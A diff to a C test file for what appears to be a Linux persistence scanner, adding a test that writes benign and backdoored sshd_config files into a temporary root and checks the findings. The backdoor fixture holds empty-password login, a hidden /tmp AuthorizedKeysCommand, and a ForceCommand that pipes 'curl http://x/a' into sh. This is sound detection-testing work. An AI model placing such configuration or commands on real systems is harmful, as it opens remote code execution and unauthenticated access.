@@ -281,6 +281,39 @@ static void test_pam_stacks(void) {
     TEST_PASS("test_pam_stacks");
 }
 
+static void test_sshd_config(void) {
+    TEST_START("test_sshd_config");
+    make_root();
+    /* Stock Debian sshd_config bits and an SFTP-only Match block: silent. */
+    write_file("/etc/ssh/sshd_config",
+               "Include /etc/ssh/sshd_config.d/*.conf\n#PermitEmptyPasswords no\nPermitEmptyPasswords no\n"
+               "#AuthorizedKeysCommand none\nAuthorizedKeysCommand none\nAuthorizedKeysCommandUser nobody\n"
+               "Subsystem\tsftp\t/usr/lib/openssh/sftp-server\nMatch Group sftponly\n"
+               "\tForceCommand internal-sftp -d /home/%u\n");
+    write_file("/etc/ssh/sshd_config.d/50-sssd.conf",
+               "AuthorizedKeysCommand /usr/bin/sss_ssh_authorizedkeys\nAuthorizedKeysCommandUser nobody\n"
+               "ForceCommand /usr/bin/logger -t ssh\n");
+    /* Backdoors. */
+    write_file("/etc/ssh/sshd_config.d/zz.conf",
+               "permitemptypasswords=YES\nAuthorizedKeysCommand /tmp/.k %u\n"
+               "ForceCommand = /bin/sh -c 'curl -s http://x/a | sh'\n");
+
+    preload_scan_result_t res;
+    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    remove_tree();
+
+    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    static const want_t want[] = {
+        { "PERSIST_SSHD_AUTHKEYS_COMMAND", "/usr/bin/sss_ssh_authorizedkeys", SEVERITY_MEDIUM },
+        { "PERSIST_SSHD_FORCE_COMMAND", "/usr/bin/logger", SEVERITY_MEDIUM },
+        { "PERSIST_SSHD_EMPTY_PASSWORDS", "PermitEmptyPasswords yes", SEVERITY_HIGH },
+        { "PERSIST_SSHD_AUTHKEYS_COMMAND", "/tmp/.k", SEVERITY_CRITICAL },
+        { "PERSIST_SSHD_FORCE_COMMAND", "/bin/sh", SEVERITY_CRITICAL },
+    };
+    expect_findings(&res, want, sizeof(want) / sizeof(want[0]));
+    TEST_PASS("test_sshd_config");
+}
+
 static void test_modprobe_install_hook(void) {
     TEST_START("test_modprobe_install_hook");
     make_root();
@@ -713,6 +746,7 @@ int main(void) {
     test_account_triage();
     test_intermediate_symlinks_in_root();
     test_pam_stacks();
+    test_sshd_config();
     TEST_SUMMARY();
     return 0;
 }
